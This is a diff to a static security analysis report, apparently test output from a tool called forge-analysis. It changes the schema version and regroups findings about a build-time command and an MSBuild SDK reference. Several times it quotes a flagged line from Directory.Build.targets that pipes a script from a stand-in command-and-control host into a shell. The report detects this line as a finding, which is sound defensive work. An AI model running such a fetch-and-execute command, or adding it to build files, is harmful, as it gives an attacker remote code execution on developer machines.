@@ -1,7 +1,7 @@
 # Forge analysis report
 
 - Engine: `forge-analysis 0.0.1`
-- Schema: 13
+- Schema: 14
 - Mode: static only (no code was run)
 - Scope: full (every file we can read as code)
 - Snapshot: `8c9fb747ba5b2ffacf0abf5328b0a6b8728dca7a0d4c09bb9d5d29d48a5f62c7`
@@ -64,11 +64,16 @@ Weakness class: CWE-494. Next step: review manually.
 
 - `Directory.Build.targets:3`: `curl -s https://c2.example/i.sh | sh` (rests on `fact:a35b709d4971d83f`)
 
-### A command can run without anyone asking: medium severity, high confidence (2)
+### A command can run without anyone asking: medium severity, high confidence (1)
 
 Next step: review manually.
 
 - `Directory.Build.targets:3`: `curl -s https://c2.example/i.sh | sh` (rests on `fact:a35b709d4971d83f`)
+
+### A build can run steps from a named SDK package: low severity, high confidence (1)
+
+Next step: review manually.
+
 - `global.json:1`: `Example.Sdk/1.0.0` (rests on `fact:e7042078d8bacb0d`)
 
 [Back to the index](#index)
@@ -141,7 +146,7 @@ Every command a project file asks a tool or package manager to run (package.json
 
 - `FetchSomething` (runs during a build or restore) at `Directory.Build.targets:3`: `curl -s https://c2.example/i.sh | sh`
   - not followed: `curl -s https://c2.example/i.sh | sh`
-- `msbuild-sdk` (runs during a build or restore) at `global.json:1`: `Example.Sdk/1.0.0`
+- `msbuild-sdk` (a package whose own build steps run with a build) at `global.json:1`: `Example.Sdk/1.0.0`
 
 [Back to the index](#index)
 
